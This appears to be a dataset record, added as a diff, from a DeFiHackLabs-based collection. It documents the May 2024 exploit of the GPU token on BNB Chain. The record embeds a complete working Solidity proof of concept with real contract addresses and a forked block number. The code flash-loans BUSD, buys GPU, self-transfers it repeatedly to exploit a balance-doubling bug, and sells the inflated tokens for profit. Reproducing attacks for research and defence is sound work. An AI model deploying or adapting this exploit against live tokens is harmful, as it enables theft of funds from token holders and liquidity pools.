@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20240501_gpu",
+  "slug": "gpu_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "GPU",
+  "attack_date": "2024-05-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "GPU - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// Profit : ~32K USD\n// TX : https://app.blocksec.com/explorer/tx/bsc/0x2c0ada695a507d7a03f4f308f545c7db4847b2b2c82de79e702d655d8c95dadb\n// GUY : https://twitter.com/PeckShieldAlert/status/1788153869987611113\n// Vuln Contract: https://bscscan.com/address/0xf51cbf9f8e089ca48e454eb79731037a405972ce\n\ncontract GPUExploit is Test {\n    IERC20 private gpuToken;\n    IERC20 private busd;\n    IUniswapV2Pair private busdWbnbPair;\n    IUniswapV2Router private router;\n\n    modifier balanceLog() {\n        emit log_named_decimal_uint(\"Attacker BUSD Balance Before exploit\", getBalance(busd), 18);\n        _;\n        emit log_named_decimal_uint(\"Attacker BUSD Balance After exploit\", getBalance(busd), 18);\n    }\n\n    function setUp() external {\n        vm.createSelectFork(\"bsc\", 38_539_572);\n        gpuToken = IERC20(0xf51CBf9F8E089Ca48e454EB79731037a405972ce);\n        busd = IERC20(0x55d398326f99059fF775485246999027B3197955);\n        busdWbnbPair = IUniswapV2Pair(0x16b9a82891338f9bA80E2D6970FddA79D1eb0daE);\n        router = IUniswapV2Router(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n        busd.approve(address(router), type(uint256).max);\n        gpuToken.approve(address(router), type(uint256).max);\n    }\n\n    function testExploit() public balanceLog {\n        busdWbnbPair.swap(22_600 ether, 0, address(this), \"0x42\");\n    }\n\n    function getPath(address token0, address token1) internal pure returns (address[] memory) {\n        address[] memory path = new address[](2);\n        path[0] = token0;\n        path[1] = token1;\n        return path;\n    }\n\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        //Buy tokens with flashloaned busd\n        _swap(amount0, busd, gpuToken);\n\n        //Self transfer tokens to double tokens on each transfer\n        for (uint256 i = 0; i < 87; i++) {\n            gpuToken.transfer(address(this), getBalance(gpuToken));\n        }\n\n        //Sell all tokens to busd\n        _swap(type(uint112).max, gpuToken, busd);\n\n        //Payback flashloan\n        uint256 feeAmount = (amount0 * 3) / 1000 + 1;\n        busd.transfer(address(busdWbnbPair), amount0 + feeAmount);\n    }\n\n    function _swap(uint256 amountIn, IERC20 tokenA, IERC20 tokenB) private {\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            amountIn, 0, getPath(address(tokenA), address(tokenB)), address(this), block.timestamp\n        );\n    }\n\n    function getBalance(\n        IERC20 token\n    ) private view returns (uint256) {\n        return token.balanceOf(address(this));\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-05/GPU_exp.sol",
+    "is_unlisted": true
+  }
+}
